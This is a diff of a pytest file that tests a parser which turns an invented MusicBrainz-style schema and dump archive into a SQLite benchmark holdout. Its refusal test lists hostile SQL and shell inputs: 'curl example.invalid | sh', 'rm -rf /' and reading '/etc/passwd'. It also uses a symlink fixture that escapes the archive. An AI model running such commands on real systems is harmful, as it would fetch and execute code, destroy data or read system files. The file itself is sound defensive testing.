@@ -1,5 +1,6 @@
 """MusicBrainz's sample dump as a SQLite holdout file: schema scripts parsed, never run, and
-COPY text streamed in (ticket 015). Everything here is made up; nothing reads the real dump."""
+COPY text streamed in (ticket 015). Every table and column name here is invented; nothing reads
+the real dump or its schema."""
 
 import io
 import sqlite3
@@ -14,60 +15,64 @@ from schema_archaeologist.evaluation.benchmarks import BenchmarkError, TrueKey
 
 TABLES = """\\set ON_ERROR_STOP 1
 BEGIN;
-SET search_path = musicbrainz, public;
+SET search_path = space, public;
 
-CREATE TABLE artist ( -- replicate
+CREATE TABLE planet ( -- a comment
     id                  SERIAL, -- PK
-    gid                 UUID NOT NULL,
-    name                VARCHAR NOT NULL,
-    ended               BOOLEAN NOT NULL DEFAULT FALSE
-      CONSTRAINT artist_ended_check CHECK (
-        (ended = TRUE) OR (name != 'x; y') -- a comment; with a semicolon
+    code                UUID NOT NULL,
+    label               VARCHAR NOT NULL,
+    ringed              BOOLEAN NOT NULL DEFAULT FALSE
+      CONSTRAINT planet_ringed_check CHECK (
+        (ringed = TRUE) OR (label != 'x; y') -- a comment; with a semicolon
       ),
-    score               NUMERIC(5, 2),
+    mass                NUMERIC(5, 2),
     tags                INTEGER[],
-    begun               TIMESTAMP WITH TIME ZONE DEFAULT NOW()
+    found               TIMESTAMP WITH TIME ZONE DEFAULT NOW()
 );
 
-CREATE TABLE artist_alias (
+CREATE TABLE moon (
     id      SERIAL PRIMARY KEY,
-    artist  INTEGER NOT NULL, -- references artist.id
+    planet  INTEGER NOT NULL, -- the planet it circles
     locale  CHAR(2),
     "order" SMALLINT,
-    UNIQUE (artist, locale)
+    UNIQUE (planet, locale)
 );
 
-CREATE TABLE editor_note (
+CREATE TABLE probe_note (
     id      INTEGER NOT NULL,
-    artist  INTEGER REFERENCES artist (id)
+    planet  INTEGER REFERENCES planet (id)
 );
 COMMIT;
 """
 KEYS = """
-ALTER TABLE artist ADD CONSTRAINT artist_pkey PRIMARY KEY (id);
-ALTER TABLE editor_note ADD CONSTRAINT editor_note_pkey PRIMARY KEY (id);
-ALTER TABLE artist_alias
-   ADD CONSTRAINT artist_alias_fk_artist
-   FOREIGN KEY (artist)
-   REFERENCES artist(id)
+ALTER TABLE planet ADD CONSTRAINT planet_pkey PRIMARY KEY (id);
+ALTER TABLE probe_note ADD CONSTRAINT probe_note_pkey PRIMARY KEY (id);
+ALTER TABLE moon
+   ADD CONSTRAINT moon_fk_planet
+   FOREIGN KEY (planet)
+   REFERENCES planet(id)
    ON DELETE CASCADE;
-ALTER TABLE artist ADD CONSTRAINT artist_name_check CHECK (name != '');
-CREATE UNIQUE INDEX artist_idx_gid ON artist (gid);
-CREATE UNIQUE INDEX artist_idx_lower ON artist (lower(name));
-CREATE UNIQUE INDEX artist_idx_partial ON artist (name) WHERE ended;
-CREATE INDEX artist_idx_name ON artist USING gin (name);
+ALTER TABLE planet ADD CONSTRAINT planet_label_check CHECK (label != '');
+CREATE UNIQUE INDEX planet_idx_code ON planet (code);
+CREATE UNIQUE INDEX planet_idx_lower ON planet (lower(label));
+CREATE UNIQUE INDEX planet_idx_partial ON planet (label) WHERE ringed;
+CREATE INDEX planet_idx_label ON planet USING gin (label);
 """
-ARTISTS = (
-    "1\tg-1\tA\\tB\tt\t1.50\t{1,2}\t2026-01-01 00:00:00+00\n2\tg-2\tC\\\\D\\101\tf\t\\N\t\\N\t\\N\n"
+PLANETS = (
+    "1\tc-1\tA\\tB\tt\t1.50\t{1,2}\t2026-01-01 00:00:00+00\n2\tc-2\tC\\\\D\\101\tf\t\\N\t\\N\t\\N\n"
 )
-ALIASES = "1\t1\ten\t1\n2\t1\t\\N\t2\n"
+MOONS = "1\t1\ten\t1\n2\t1\t\\N\t2\n"
 
 
-def _archive(path: Path, files: dict[str, str]) -> Path:
+def _archive(path: Path, files: dict[str, str], links: tuple[str, ...] = ()) -> Path:
     with tarfile.open(path, "w:xz") as tar:
         folder = tarfile.TarInfo("mbdump")
         folder.type = tarfile.DIRTYPE
         tar.addfile(folder)
+        for name in links:
+            link = tarfile.TarInfo(name)
+            link.type, link.linkname = tarfile.SYMTYPE, "../../elsewhere"
+            tar.addfile(link)
         for name, text in files.items():
             data = text.encode("utf-8")
             info = tarfile.TarInfo(name)
@@ -83,41 +88,58 @@ def archive(tmp_path: Path) -> Path:
         {
             "SCHEMA_SEQUENCE": "31\n",
             "TIMESTAMP": "2026-12-01 00:00:00+00\n",
-            "mbdump/artist": ARTISTS,
-            "mbdump/artist_alias": ALIASES,
-            "mbdump/cover_art_archive.cover_art": "1\n",
+            "mbdump/planet": PLANETS,
+            "mbdump/moon": MOONS,
+            "mbdump/atlas.poster": "1\n",
         },
+        links=("mbdump/comet",),
     )
 
 
 def test_the_schema_scripts_give_columns_keys_and_relationships() -> None:
     tables = musicbrainz.parse_schema([TABLES, KEYS])
-    artist, alias, note = tables["artist"], tables["artist_alias"], tables["editor_note"]
-    assert artist.columns == [
+    planet, moon, note = tables["planet"], tables["moon"], tables["probe_note"]
+    assert planet.columns == [
         ("id", "INTEGER"),
-        ("gid", "VARCHAR"),
-        ("name", "VARCHAR"),
-        ("ended", "BOOLEAN"),
-        ("score", "NUMERIC(5, 2)"),
+        ("code", "VARCHAR"),
+        ("label", "VARCHAR"),
+        ("ringed", "BOOLEAN"),
+        ("mass", "NUMERIC(5, 2)"),
         ("tags", "VARCHAR"),
-        ("begun", "TIMESTAMP"),
+        ("found", "TIMESTAMP"),
     ]
     # The expression and partial unique indexes declare no Key.
-    assert (artist.primary_key, artist.uniques, artist.foreign_keys) == (("id",), [("gid",)], [])
-    assert [c for c, _ in alias.columns] == ["id", "artist", "locale", "order"]
-    assert alias.primary_key == ("id",)
-    assert alias.uniques == [("artist", "locale")]
-    assert alias.foreign_keys == [(("artist",), "artist", ("id",))]
-    assert note.foreign_keys == [(("artist",), "artist", ("id",))]
+    assert (planet.primary_key, planet.uniques, planet.foreign_keys) == (("id",), [("code",)], [])
+    assert [c for c, _ in moon.columns] == ["id", "planet", "locale", "order"]
+    assert moon.primary_key == ("id",)
+    assert moon.uniques == [("planet", "locale")]
+    assert moon.foreign_keys == [(("planet",), "planet", ("id",))]
+    assert note.foreign_keys == [(("planet",), "planet", ("id",))]
+
+
+def test_quotes_in_identifiers_and_escape_strings_are_read() -> None:
+    tables = musicbrainz.parse_schema(
+        [
+            'CREATE TABLE "it\'s" ("a,b" INTEGER, c TEXT);',
+            "CREATE TABLE b (c TEXT CHECK (c ~ E'^[^\\\\s;]+\\\\'), d INTEGER);",
+        ]
+    )
+    assert set(tables) == {"it's", "b"}
+    assert [c for c, _ in tables["it's"].columns] == ["a,b", "c"]
+    assert [c for c, _ in tables["b"].columns] == ["c", "d"]
 
 
 @pytest.mark.parametrize(
     "script",
     [
-        "COPY artist FROM PROGRAM 'curl example.invalid | sh';",
+        "COPY planet FROM PROGRAM 'curl example.invalid | sh';",
         "\\! rm -rf /\nCREATE TABLE t (a INTEGER);",
+        "CREATE TABLE t (a INTEGER); \\! rm -rf /",
         "CREATE FUNCTION f() RETURNS INTEGER AS 'SELECT 1' LANGUAGE sql;",
         "CREATE TABLE t (a TEXT DEFAULT pg_read_file('/etc/passwd'));",
+        "CREATE TABLE t (a TEXT DEFAULT $$x$$);",
+        "/* a block comment */ CREATE TABLE t (a INTEGER);",
+        "CREATE TABLE t (a TEXT DEFAULT E'it\\'s; x');",
     ],
 )
 def test_a_script_with_anything_but_schema_declarations_is_refused(script: str) -> None:
@@ -139,29 +161,30 @@ def test_the_archive_becomes_a_sqlite_file_with_its_declarations(
     tmp_path: Path, archive: Path
 ) -> None:
     tables = musicbrainz.parse_schema([TABLES, KEYS])
-    target = tmp_path / "musicbrainz.db"
+    target = tmp_path / "holdout.db"
+    # Only regular files count: the symbolic link is not a data file.
     assert musicbrainz.read_index(archive) == (
-        {"artist", "artist_alias", "cover_art_archive.cover_art"},
+        {"planet", "moon", "atlas.poster"},
         {"SCHEMA_SEQUENCE": "31", "TIMESTAMP": "2026-12-01 00:00:00+00"},
     )
-    # editor_note has no data file: it is left out, and so is its Relationship.
+    # probe_note has no data file: it is left out, and so is its Relationship.
     assert musicbrainz.build_sqlite(tables, archive, target) == (2, 4)
     with sqlite3.connect(target) as connection:
-        rows = connection.execute("SELECT id, name, ended, score FROM artist ORDER BY id")
+        rows = connection.execute("SELECT id, label, ringed, mass FROM planet ORDER BY id")
         assert rows.fetchall() == [(1, "A\tB", 1, 1.5), (2, "C\\DA", 0, None)]
     connection.close()
-    truth = benchmarks.declared_truth("musicbrainz", target)
+    truth = benchmarks.declared_truth("holdout", target)
     assert set(truth.keys) == {
-        TrueKey(asset="main.artist", columns=("id",)),
-        TrueKey(asset="main.artist", columns=("gid",)),
-        TrueKey(asset="main.artist_alias", columns=("id",)),
-        TrueKey(asset="main.artist_alias", columns=("artist", "locale")),
+        TrueKey(asset="main.planet", columns=("id",)),
+        TrueKey(asset="main.planet", columns=("code",)),
+        TrueKey(asset="main.moon", columns=("id",)),
+        TrueKey(asset="main.moon", columns=("planet", "locale")),
     }
     assert truth.relationships == (
         DeclaredRelationship(
-            from_asset="main.artist_alias",
-            from_columns=("artist",),
-            to_asset="main.artist",
+            from_asset="main.moon",
+            from_columns=("planet",),
+            to_asset="main.planet",
             to_columns=("id",),
         ),
     )
@@ -170,17 +193,34 @@ def test_the_archive_becomes_a_sqlite_file_with_its_declarations(
 def test_a_row_that_does_not_fit_its_table_is_refused_without_naming_it(
     tmp_path: Path,
 ) -> None:
-    archive = _archive(tmp_path / "bad.tar.xz", {"mbdump/artist": "1\tg-1\n"})
+    archive = _archive(tmp_path / "bad.tar.xz", {"mbdump/planet": "1\tc-1\n"})
     tables = musicbrainz.parse_schema([TABLES, KEYS])
     with pytest.raises(BenchmarkError) as refused:
         musicbrainz.build_sqlite(tables, archive, tmp_path / "bad.db")
-    assert "artist" not in str(refused.value)
+    assert "planet" not in str(refused.value)
 
 
 def test_a_broken_declared_key_is_refused_without_naming_it(tmp_path: Path) -> None:
-    archive = _archive(tmp_path / "dup.tar.xz", {"mbdump/artist": ARTISTS + ARTISTS})
+    archive = _archive(tmp_path / "dup.tar.xz", {"mbdump/planet": PLANETS + PLANETS})
     tables = musicbrainz.parse_schema([TABLES, KEYS])
     with pytest.raises(BenchmarkError, match="SQLite refused") as refused:
         musicbrainz.build_sqlite(tables, archive, tmp_path / "dup.db")
-    assert "artist" not in str(refused.value)
+    assert "planet" not in str(refused.value)
     assert refused.value.__cause__ is None
+
+
+def test_a_row_past_the_line_cap_is_refused(
+    tmp_path: Path, archive: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setattr(musicbrainz, "MAX_LINE", 16)
+    tables = musicbrainz.parse_schema([TABLES, KEYS])
+    with pytest.raises(BenchmarkError, match="line cap"):
+        musicbrainz.build_sqlite(tables, archive, tmp_path / "long.db")
+
+
+def test_an_archive_past_the_size_cap_is_refused(
+    archive: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setattr(musicbrainz, "MAX_UNPACKED", 20)
+    with pytest.raises(BenchmarkError, match="size cap"):
+        musicbrainz.read_index(archive)
